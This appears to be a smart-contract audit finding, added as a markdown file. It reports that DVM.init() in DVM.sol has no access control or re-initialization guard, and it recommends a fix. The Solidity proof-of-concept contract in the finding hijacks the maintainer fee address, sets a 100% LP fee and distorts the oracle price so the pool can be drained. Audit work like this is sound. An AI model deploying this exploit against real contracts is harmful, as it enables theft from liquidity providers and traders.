@@ -1,0 +1,115 @@
+# Access Control Analysis for DVM Smart Contracts
+
+## Critical Finding: Unprotected `init()` Function in DVM Contract
+
+### Vulnerable Function: `DVM.init()`
+
+**Location:** DVM.sol, `DVM` contract (the final contract definition)
+
+```solidity
+function init(
+    address maintainer,
+    address baseTokenAddress,
+    address quoteTokenAddress,
+    uint256 lpFeeRate,
+    address mtFeeRateModel,
+    uint256 i,
+    uint256 k,
+    bool isOpenTWAP
+) external {
+    // ... sets all critical state variables with NO access control
+}
+```
+
+### Reason: 
+
+The `init()` function sets **all critical pool parameters** but has **no access control whatsoever**. It lacks both:
+1. An `onlyOwner` modifier (the DVM contract doesn't even inherit from `InitializableOwnable`)
+2. A `notInitialized` guard to prevent re-initialization
+
+This means **any external address can call `init()` at any time**, even after the pool has been initialized and has active liquidity. An attacker can:
+
+- **Change `_MAINTAINER_`** to their own address, redirecting all future trading fees
+- **Manipulate `_I_`** (oracle price) to cause severe pricing distortions
+- **Set `_K_`** (slippage factor) to extreme values
+- **Set `_LP_FEE_RATE_`** to 100% to steal from traders
+- **Replace `_MT_FEE_RATE_MODEL_`** with a malicious contract
+
+### Proof of Concept:
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity 0.6.9;
+pragma experimental ABIEncoderV2;
+
+import "./DVM.sol";
+
+contract PoC_Attacker {
+    DVM public targetDVM;
+    
+    constructor(address _dvm) public {
+        targetDVM = DVM(_dvm);
+    }
+    
+    // Attack 1: Re-initialize an already active pool
+    function stealFees() external {
+        // Overwrite maintainer to attacker's address
+        // All future mtFees will be sent to the attacker
+        targetDVM.init(
+            address(this),                    // maintainer = attacker
+            address(targetDVM._BASE_TOKEN_()),
+            address(targetDVM._QUOTE_TOKEN_()),
+            targetDVM._LP_FEE_RATE_(),
+            address(targetDVM._MT_FEE_RATE_MODEL_()),
+            targetDVM._I_(),
+            targetDVM._K_(),
+            targetDVM._IS_OPEN_TWAP_()
+        );
+        // Now all trading fees go to the attacker
+    }
+    
+    // Attack 2: Manipulate oracle price to steal from LPs
+    function manipulatePrice() external {
+        // Set extreme oracle price to cause massive slippage
+        targetDVM.init(
+            targetDVM._MAINTAINER_(),
+            address(targetDVM._BASE_TOKEN_()),
+            address(targetDVM._QUOTE_TOKEN_()),
+            10**18,                           // 100% LP fee rate
+            address(0),
+            1,                                // distorted price
+            0,
+            false
+        );
+        // Now trade with distorted pricing to drain the pool
+    }
+}
+```
+
+### Recommended Fix:
+
+The `init()` function should be protected with both initialization guard and ownership control:
+
+```solidity
+contract DVM is DVMTrader, DVMFunding, InitializableOwnable {
+    bool private _DVM_INITIALIZED_;
+    
+    modifier notInitializedDVM() {
+        require(!_DVM_INITIALIZED_, "DVM_ALREADY_INITIALIZED");
+        _;
+    }
+    
+    function init(
+        address maintainer,
+        // ... other params
+    ) external notInitializedDVM {
+        _DVM_INITIALIZED_ = true;
+        initOwner(msg.sender);  // Set caller as owner
+        // ... rest of initialization
+    }
+}
+```
+
+---
+
+**Summary:** Function `DVM.init()` has a critical access control issue. It allows any caller to initialize or re-initialize the pool with arbitrary parameters, enabling fee theft, price manipulation, and potential draining of pool liquidity. The function should be restricted to authorized deployers and should prevent re-initialization.
